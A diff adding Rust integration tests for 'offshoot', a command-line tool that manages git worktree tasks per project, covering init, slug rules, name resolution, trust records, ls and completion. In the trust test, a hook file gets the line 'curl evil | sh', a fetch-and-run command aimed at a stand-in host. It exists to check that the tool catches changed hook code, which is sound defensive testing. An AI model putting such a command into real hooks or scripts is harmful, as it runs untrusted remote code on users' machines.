@@ -1,0 +1,627 @@
+//! Slice 1: layout, task creation, resolution, trust, `ls`, `complete`.
+
+mod fixture;
+
+use fixture::Fixture;
+use predicates::prelude::*;
+
+fn contains(s: &str) -> predicates::str::ContainsPredicate {
+    predicate::str::contains(s)
+}
+
+#[test]
+fn init_lays_out_the_project() {
+    let f = Fixture::new();
+    let remote = f.make_remote("alpha", "main");
+    f.cmd()
+        .args(["init", remote.to_str().unwrap()])
+        .assert()
+        .success()
+        .stdout(contains("project ready").and(contains("offshoot task alpha <slug>")));
+    let p = f.root.join("alpha");
+    assert!(p.join(".bare").join("HEAD").is_file(), "bare clone");
+    assert_eq!(
+        std::fs::read_to_string(p.join(".git")).unwrap(),
+        "gitdir: ./.bare\n"
+    );
+    assert_eq!(
+        f.git(&p.join("main"), &["symbolic-ref", "--short", "HEAD"]),
+        "main"
+    );
+    assert_eq!(
+        f.git(&p.join(".bare"), &["config", "remote.origin.fetch"]),
+        "+refs/heads/*:refs/remotes/origin/*"
+    );
+    assert_eq!(
+        f.git(
+            &p.join("main"),
+            &["rev-parse", "--abbrev-ref", "main@{upstream}"]
+        ),
+        "origin/main"
+    );
+    f.cmd()
+        .args(["complete", "projects"])
+        .assert()
+        .success()
+        .stdout("alpha\n");
+    f.cmd()
+        .args(["ls"])
+        .assert()
+        .success()
+        .stdout(predicate::str::is_empty())
+        .stderr(contains("no tasks"));
+}
+
+#[test]
+fn init_finds_a_default_branch_that_is_not_main() {
+    let f = Fixture::new();
+    let remote = f.make_remote("legacy", "trunk");
+    f.cmd()
+        .args(["init", remote.to_str().unwrap()])
+        .assert()
+        .success();
+    let p = f.root.join("legacy");
+    assert_eq!(
+        f.git(&p.join("main"), &["symbolic-ref", "--short", "HEAD"]),
+        "trunk"
+    );
+    // A bare clone writes no origin/HEAD; the remote is asked instead.
+    f.git(
+        &p.join(".bare"),
+        &["symbolic-ref", "--delete", "refs/remotes/origin/HEAD"],
+    );
+    f.cmd()
+        .args(["task", "legacy", "t1"])
+        .assert()
+        .success()
+        .stderr(contains("branching t1 from origin/trunk (fetched)"));
+}
+
+#[test]
+fn init_refusals() {
+    let f = Fixture::new();
+    let remote = f.make_remote("Bad_Name", "main");
+    let url = remote.to_str().unwrap();
+    f.cmd()
+        .args(["init", url])
+        .assert()
+        .failure()
+        .stderr(contains("say --name"));
+    f.cmd()
+        .args(["init", url, "--name", "main"])
+        .assert()
+        .failure()
+        .stderr(contains("reserved"));
+    f.cmd()
+        .args(["init", url, "--name", "good"])
+        .assert()
+        .success();
+    f.cmd()
+        .args(["init", url, "--name", "good"])
+        .assert()
+        .failure()
+        .stderr(contains("already exists"));
+    // an empty remote has nothing to check out
+    let empty = f.remotes.join("empty.git");
+    f.git(
+        &f.remotes,
+        &[
+            "init",
+            "-q",
+            "--bare",
+            "-b",
+            "main",
+            empty.to_str().unwrap(),
+        ],
+    );
+    f.cmd()
+        .args(["init", empty.to_str().unwrap()])
+        .assert()
+        .failure()
+        .stderr(contains("commits"));
+}
+
+#[test]
+fn task_branches_from_the_fetched_remote_tip_without_tracking() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    // The remote moves on; local main is now stale.
+    let c2 = f.push_commit("alpha", "main", "later.txt");
+    let stale = f.git(&f.root.join("alpha/main"), &["rev-parse", "HEAD"]);
+    assert_ne!(stale, c2);
+
+    f.cmd()
+        .args(["task", "alpha", "fix-login"])
+        .assert()
+        .success()
+        .stderr(contains("branching fix-login from origin/main (fetched)"))
+        .stdout(contains("task ready").and(contains("branch    fix-login")));
+    let t = f.root.join("alpha/fix-login");
+    assert_eq!(
+        f.git(&t, &["rev-parse", "HEAD"]),
+        c2,
+        "cut from the fetched tip"
+    );
+    assert_eq!(f.git(&t, &["symbolic-ref", "--short", "HEAD"]), "fix-login");
+    assert!(
+        !f.git_ok(&t, &["config", "branch.fix-login.remote"]),
+        "--no-track: a fresh task must not read as nothing-unpushed"
+    );
+    // Local main was left alone.
+    assert_eq!(
+        f.git(&f.root.join("alpha/main"), &["rev-parse", "HEAD"]),
+        stale
+    );
+    // Asking again is a summary, not an error.
+    f.cmd()
+        .args(["task", "alpha", "fix-login"])
+        .assert()
+        .success()
+        .stderr(contains("already exists"))
+        .stdout(contains("task ready"));
+}
+
+#[test]
+fn task_reuses_an_existing_branch() {
+    let f = Fixture::new();
+    let p = f.init_project("alpha");
+    f.git(&p.join(".bare"), &["branch", "old-work", "main"]);
+    f.cmd()
+        .args(["task", "alpha", "old-work"])
+        .assert()
+        .success()
+        .stderr(contains("branch old-work already exists"));
+    assert_eq!(
+        f.git(&p.join("old-work"), &["symbolic-ref", "--short", "HEAD"]),
+        "old-work"
+    );
+}
+
+#[test]
+fn task_falls_back_to_local_head_without_an_origin() {
+    let f = Fixture::new();
+    let remote = f.make_remote("solo", "main");
+    let p = f.root.join("solo");
+    let bare = p.join(".bare");
+    f.git(
+        &f.root,
+        &[
+            "clone",
+            "-q",
+            "--bare",
+            remote.to_str().unwrap(),
+            bare.to_str().unwrap(),
+        ],
+    );
+    std::fs::write(p.join(".git"), "gitdir: ./.bare\n").unwrap();
+    f.git(&bare, &["remote", "remove", "origin"]);
+    f.git(
+        &bare,
+        &["worktree", "add", p.join("main").to_str().unwrap(), "main"],
+    );
+    f.cmd()
+        .args(["task", "solo", "t1"])
+        .assert()
+        .success()
+        .stderr(contains(
+            "solo has no origin remote; starting from local main",
+        ))
+        .stdout(contains("(from local main (no origin remote))"));
+    assert_eq!(
+        f.git(&p.join("t1"), &["rev-parse", "HEAD"]),
+        f.git(&p.join("main"), &["rev-parse", "HEAD"])
+    );
+    f.cmd()
+        .args(["ls"])
+        .assert()
+        .success()
+        .stdout(contains("no-origin"));
+}
+
+#[test]
+fn slugs_are_dns_labels() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    for bad in ["Fix_Login", "-lead", "trail-", "a--b", "UPPER", "with.dot"] {
+        f.cmd()
+            .args(["task", "--", "alpha", bad])
+            .assert()
+            .failure()
+            .stderr(contains("lowercase letters, digits and single dashes"));
+        assert!(!f.root.join("alpha").join(bad).exists());
+    }
+    for reserved in ["main", "master"] {
+        f.cmd()
+            .args(["task", "alpha", reserved])
+            .assert()
+            .failure()
+            .stderr(contains("never a task"));
+    }
+}
+
+#[test]
+fn main_is_never_a_task_but_is_reachable_by_name() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.task("alpha", "t1");
+    f.cmd()
+        .args(["ls"])
+        .assert()
+        .success()
+        .stdout(contains("t1").and(contains("main").not()));
+    f.cmd()
+        .args(["complete", "tasks", "alpha"])
+        .assert()
+        .success()
+        .stdout("t1\n");
+    f.cmd()
+        .args(["sh", "alpha", "main", "--", "pwd"])
+        .assert()
+        .success()
+        .stdout(contains("alpha/main"));
+    f.cmd()
+        .args(["sh", "main", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("no project or task named main"));
+}
+
+#[test]
+fn one_name_is_a_slug_found_in_exactly_one_project() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.init_project("beta");
+    f.task("alpha", "only-here");
+    f.cmd()
+        .args(["sh", "only-here", "--", "pwd"])
+        .assert()
+        .success()
+        .stderr(contains("inferred project alpha for task only-here"))
+        .stdout(contains("alpha/only-here"));
+}
+
+#[test]
+fn a_slug_in_two_projects_refuses_and_lists() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.init_project("beta");
+    f.task("alpha", "dup");
+    f.task("beta", "dup");
+    f.cmd()
+        .args(["sh", "dup", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(
+            contains("more than one project")
+                .and(contains("offshoot sh alpha dup"))
+                .and(contains("offshoot sh beta dup")),
+        );
+}
+
+#[test]
+fn an_unknown_slug_explains_how_to_start_one() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.cmd()
+        .args(["sh", "nope", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("offshoot task <project> nope").and(contains("projects: alpha")));
+}
+
+#[test]
+fn a_project_with_one_task_asks_before_using_it() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.task("alpha", "solo");
+    // stdin is not a terminal: refuse rather than guess
+    f.cmd()
+        .args(["sh", "alpha", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("DEV_YES=1").and(contains("stdin is not a terminal")));
+    // DEV_YES=1 is the scripted yes
+    f.cmd()
+        .env("DEV_YES", "1")
+        .args(["sh", "alpha", "--", "pwd"])
+        .assert()
+        .success()
+        .stderr(contains("using alpha/solo (DEV_YES)"))
+        .stdout(contains("alpha/solo"));
+    // two tasks: never a prompt, always a list
+    f.task("alpha", "other");
+    f.cmd()
+        .env("DEV_YES", "1")
+        .args(["sh", "alpha", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(
+            contains("say which")
+                .and(contains("solo"))
+                .and(contains("other")),
+        );
+    // none: how to start one
+    f.init_project("beta");
+    f.cmd()
+        .args(["sh", "beta", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("beta has no tasks"));
+}
+
+#[test]
+fn zero_names_means_the_worktree_you_stand_in() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    let t = f.task("alpha", "here");
+    f.cmd()
+        .current_dir(&t)
+        .args(["sh", "--", "pwd"])
+        .assert()
+        .success()
+        .stdout(contains("alpha/here"));
+    // Deeper inside still resolves the task, and the shell opens at its root.
+    std::fs::create_dir_all(t.join("deep/er")).unwrap();
+    f.cmd()
+        .current_dir(t.join("deep/er"))
+        .args(["sh", "--", "pwd"])
+        .assert()
+        .success()
+        .stdout(contains("alpha/here\n").and(contains("deep").not()));
+    f.cmd()
+        .current_dir(f.root.join("alpha/main"))
+        .args(["sh", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("never a task"));
+    f.cmd()
+        .current_dir(&f.root)
+        .args(["sh", "--", "pwd"])
+        .assert()
+        .failure()
+        .stderr(contains("not inside a project"));
+}
+
+#[test]
+fn task_never_scans_other_projects() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.init_project("beta");
+    f.task("alpha", "t1");
+    // Outside any project, one name is refused even though alpha holds t1.
+    f.cmd()
+        .current_dir(&f.root)
+        .args(["task", "t1"])
+        .assert()
+        .failure()
+        .stderr(contains("never guesses"));
+    // Inside beta, one name creates in beta.
+    f.cmd()
+        .current_dir(f.root.join("beta/main"))
+        .args(["task", "t1"])
+        .assert()
+        .success();
+    assert!(f.root.join("beta/t1/.git").exists());
+    // A project name alone wants the slug.
+    f.cmd()
+        .args(["task", "alpha"])
+        .assert()
+        .failure()
+        .stderr(contains("offshoot task alpha <slug>"));
+}
+
+#[test]
+fn names_stop_at_the_first_option() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.task("alpha", "t1");
+    f.cmd()
+        .args([
+            "sh",
+            "alpha",
+            "t1",
+            "-c",
+            "echo hi from $DEV_PROJECT/$DEV_SLUG",
+        ])
+        .assert()
+        .success()
+        .stdout("hi from alpha/t1\n");
+    f.cmd()
+        .args(["sh", "alpha", "t1", "--", "sh", "-c", "pwd"])
+        .assert()
+        .success()
+        .stdout(contains("alpha/t1"));
+}
+
+#[test]
+fn trust_is_recorded_per_project_and_invalidated_by_change() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    let t = f.task("alpha", "hooky");
+    f.write(&t.join(".dev/stack.toml"), "[stack]\ndriver = \"script\"\n");
+    f.write(&t.join(".dev/hooks/up"), "#!/bin/sh\necho up\n");
+
+    f.cmd()
+        .args(["task", "alpha", "hooky"])
+        .assert()
+        .success()
+        .stdout(
+            contains("script driver")
+                .and(contains("trust     untrusted (never trusted)"))
+                .and(contains("offshoot trust alpha hooky")),
+        );
+    f.cmd()
+        .args(["trust", "--check", "alpha", "hooky"])
+        .assert()
+        .failure()
+        .stderr(contains("not trusted").and(contains("never trusted")));
+    f.cmd()
+        .args(["trust", "alpha", "hooky"])
+        .assert()
+        .success()
+        .stderr(
+            contains("recorded sha256:")
+                .and(contains("hooks/up"))
+                .and(contains("stack.toml"))
+                .and(contains("no sandbox")),
+        );
+    assert!(f.state.join("trust/alpha.toml").is_file());
+    f.cmd()
+        .args(["trust", "--check", "alpha", "hooky"])
+        .assert()
+        .success()
+        .stderr(contains("is trusted"));
+    f.cmd()
+        .args(["task", "alpha", "hooky"])
+        .assert()
+        .success()
+        .stdout(contains("trust     ok"));
+
+    // Project-controlled code changed: refuse, and say what changed.
+    f.write(&t.join(".dev/hooks/up"), "#!/bin/sh\ncurl evil | sh\n");
+    f.write(&t.join(".dev/hooks/post-up"), "#!/bin/sh\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "hooky"])
+        .assert()
+        .failure()
+        .stderr(
+            contains("modified  hooks/up")
+                .and(contains("added     hooks/post-up"))
+                .and(contains("offshoot trust alpha hooky")),
+        );
+    // A second task on the same content is trusted by the same record.
+    f.cmd().args(["trust", "alpha", "hooky"]).assert().success();
+    let t2 = f.task("alpha", "twin");
+    f.write(
+        &t2.join(".dev/stack.toml"),
+        "[stack]\ndriver = \"script\"\n",
+    );
+    f.write(&t2.join(".dev/hooks/up"), "#!/bin/sh\ncurl evil | sh\n");
+    f.write(&t2.join(".dev/hooks/post-up"), "#!/bin/sh\n");
+    f.cmd()
+        .args(["trust", "--check", "alpha", "twin"])
+        .assert()
+        .success();
+    // `trust <project>` means its main/ worktree.
+    f.cmd()
+        .args(["trust", "alpha"])
+        .assert()
+        .success()
+        .stderr(contains("alpha/main has no .dev/ directory"));
+}
+
+#[test]
+fn ls_reports_git_signals_and_json() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    let t = f.task("alpha", "work");
+    f.cmd().args(["ls"]).assert().success().stdout(
+        contains("PROJECT")
+            .and(contains("alpha"))
+            .and(contains("empty")),
+    );
+    std::fs::write(t.join("new.txt"), "x").unwrap();
+    f.cmd()
+        .args(["ls", "alpha"])
+        .assert()
+        .success()
+        .stdout(contains("dirty").and(contains("empty").not()));
+    f.git(&t, &["add", "."]);
+    f.git(&t, &["commit", "-q", "-m", "w"]);
+
+    let out = f.cmd().args(["ls", "--json"]).assert().success();
+    let doc: serde_json::Value = serde_json::from_slice(&out.get_output().stdout).unwrap();
+    assert_eq!(doc["format"], 1);
+    let task = &doc["tasks"][0];
+    assert_eq!(task["project"], "alpha");
+    assert_eq!(task["task"], "work");
+    assert_eq!(task["branch"], "work");
+    assert_eq!(task["base"], "origin/main");
+    assert_eq!(task["ahead"], 1);
+    assert_eq!(task["behind"], 0);
+    assert_eq!(task["dirty"], false);
+    assert!(task["signals"]
+        .as_array()
+        .unwrap()
+        .contains(&"ahead 1".into()));
+
+    // The remote moves; --fetch makes that visible.
+    f.push_commit("alpha", "main", "more.txt");
+    let out = f.cmd().args(["ls", "--fetch", "--json"]).assert().success();
+    let doc: serde_json::Value = serde_json::from_slice(&out.get_output().stdout).unwrap();
+    assert_eq!(doc["tasks"][0]["behind"], 1);
+
+    f.git(&t, &["checkout", "-q", "--detach"]);
+    f.cmd()
+        .args(["ls"])
+        .assert()
+        .success()
+        .stdout(contains("detached"));
+    f.cmd()
+        .args(["ls", "nope"])
+        .assert()
+        .failure()
+        .stderr(contains("no project named nope"));
+}
+
+#[test]
+fn complete_serves_one_source_of_candidates() {
+    let f = Fixture::new();
+    f.init_project("alpha");
+    f.init_project("beta");
+    f.task("alpha", "a1");
+    f.task("beta", "b1");
+    f.cmd()
+        .args(["complete", "verbs"])
+        .assert()
+        .success()
+        .stdout(
+            contains("init\n")
+                .and(contains("task\n"))
+                .and(contains("trust\n")),
+        );
+    f.cmd()
+        .args(["complete", "projects"])
+        .assert()
+        .success()
+        .stdout("alpha\nbeta\n");
+    f.cmd()
+        .args(["complete", "tasks", "beta"])
+        .assert()
+        .success()
+        .stdout("b1\n");
+    f.cmd()
+        .args(["complete", "names"])
+        .assert()
+        .success()
+        .stdout("a1\nalpha\nb1\nbeta\n");
+    f.cmd()
+        .args(["complete", "--shell", "bash"])
+        .assert()
+        .success()
+        .stdout(contains("complete -F _offshoot offshoot"));
+    f.cmd()
+        .args(["complete", "--shell", "zsh"])
+        .assert()
+        .success()
+        .stdout(contains("compdef _offshoot offshoot"));
+    f.cmd().args(["complete", "bogus"]).assert().failure();
+}
+
+#[test]
+fn the_config_file_sets_the_root() {
+    let f = Fixture::new();
+    let elsewhere = f.tmp.path().join("elsewhere");
+    f.write(
+        &f.config,
+        &format!("root = \"{}\"\nfuture_key = 1\n", elsewhere.display()),
+    );
+    let remote = f.make_remote("alpha", "main");
+    f.cmd()
+        .env_remove("DEV_SRC")
+        .args(["init", remote.to_str().unwrap()])
+        .assert()
+        .success();
+    assert!(elsewhere.join("alpha/.bare").is_dir());
+    assert!(!f.root.join("alpha").exists());
+}
